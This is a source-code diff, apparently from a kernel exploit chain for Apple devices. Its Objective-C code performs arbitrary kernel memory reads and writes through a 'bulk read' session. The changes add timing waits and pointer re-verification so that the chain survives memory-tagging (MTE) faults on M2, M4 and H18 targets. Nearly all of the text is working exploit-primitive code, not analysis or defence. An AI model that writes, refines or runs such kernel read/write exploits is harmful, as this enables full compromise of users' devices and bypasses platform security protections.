@@ -395,12 +395,21 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
+    // A two-map or completed-load carrier can leave its final mapped store in
+    // flight when the load call returns (same 1200 ms bound used by
+    // write64ExactAtAddress and teardown). Give the freeze stores that window
+    // before sampling the pointer through the frozen ack cache.
+    if (_target.zeroMapCount == 2 || _target.acceptsCompletedLoad) {
+        usleep(1200 * 1000);
+    }
     // The H18 max carrier can touch the neighboring qword. When the primary
     // cache data pointer sits there, it can lose its MTE tag and the frozen
     // host_statistics64 copyout below faults in the kernel (Kernel tag check
-    // fault). Read the pointer back through the frozen ack cache (which never
-    // dereferences it) and put the original tagged/static pointer back before
-    // the host statistics call.
+    // fault). On M2/subtype-5 and M4 targets, chain logs also showed
+    // observed == expected right here followed by an immediate memcpy fault
+    // on a foreign tagged pointer in [control+0x18] (#214, #311, #392, #291,
+    // #107 Family A). Never trust that single sample: always rewrite the
+    // original pointer and verify it stays stable before any primary copyout.
     uint64_t pointerAfterFreeze = 0;
     NSError *afterFreezeError = nil;
     if (![self copyBulkReadAcknowledgedPointer:&pointerAfterFreeze
@@ -418,26 +427,40 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     [self emit:[NSString stringWithFormat:
         @"KBULK FREEZE_POINTER observed=%@ expected=%@",
         KRWHex64(pointerAfterFreeze), KRWHex64(originalData)]];
-    if (pointerAfterFreeze != originalData) {
-        NSError *restoreError = nil;
-        BOOL restored = [self write64ExactAtAddress:primaryPointerField
-                                              value:originalData
+    NSError *restoreError = nil;
+    BOOL restored = [self write64ExactAtAddress:primaryPointerField
+                                          value:originalData
+                                          error:&restoreError];
+    if (restored) {
+        restored = [self waitForBulkReadDataPointer:originalData
                                               error:&restoreError];
-        if (restored) {
-            restored = [self waitForBulkReadDataPointer:originalData
-                                                  error:&restoreError];
+    }
+    if (restored) {
+        // Confirm the pointer did not change again right after the first ack
+        // match (late trailing store window) before dereferencing it.
+        usleep(50 * 1000);
+        uint64_t confirmPointer = 0;
+        restored = [self copyBulkReadAcknowledgedPointer:&confirmPointer
+                                                  error:&restoreError] &&
+            confirmPointer == originalData;
+        if (!restored && !restoreError) {
+            restoreError = [NSError errorWithDomain:KRWBulkErrorDomain code:84
+                userInfo:@{NSLocalizedDescriptionKey:
+                    [NSString stringWithFormat:
+                        @"primary pointer changed after repair: %@",
+                        KRWHex64(confirmPointer)]}];
         }
-        if (!restored) {
-            NSError *cleanupError = nil;
-            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
-            return [self fail:[NSString stringWithFormat:
-                @"bulk primary-cache pointer restore failed: %@; cleanup=%@%@",
-                restoreError.localizedDescription ?: @"unknown",
-                cleaned ? @"succeeded" : @"failed",
-                cleanupError ? [NSString stringWithFormat:@" (%@)",
-                    cleanupError.localizedDescription] : @""]
-                             code:84 error:error];
-        }
+    }
+    if (!restored) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk primary-cache pointer restore failed: %@; cleanup=%@%@",
+            restoreError.localizedDescription ?: @"unknown",
+            cleaned ? @"succeeded" : @"failed",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
     }
     NSData *frozen = BulkHostStatisticsCacheCopy(
         _target.bulkReadFlavor, _target.bulkReadCount, 1,
